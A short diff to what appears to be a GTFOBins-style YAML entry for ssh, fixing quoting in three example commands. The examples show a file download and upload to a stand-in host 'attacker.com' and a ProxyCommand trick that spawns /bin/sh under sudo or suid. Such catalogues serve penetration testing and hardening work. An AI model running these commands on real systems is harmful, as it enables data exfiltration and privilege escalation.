@@ -2,7 +2,7 @@
 functions:
   download:
   - code: |-
-      ssh user@attacker.com 'cat /path/to/input-file"
+      ssh user@attacker.com 'cat /path/to/input-file'
     contexts:
       sudo:
       suid:
@@ -27,7 +27,7 @@ functions:
       suid:
       unprivileged:
   - code: |-
-      ssh -o ProxyCommand=';/bin/sh 0<&2 1>&2' x
+      ssh -o 'ProxyCommand=;/bin/sh 0<&2 1>&2' x
     contexts:
       sudo:
       unprivileged:
@@ -47,7 +47,7 @@ functions:
       unprivileged:       
   upload:
   - code: |-
-      echo DATA | ssh user@attacker.com 'cat >/path/to/output-file"
+      echo DATA | ssh user@attacker.com 'cat >/path/to/output-file'
     contexts:
       sudo:
       suid:
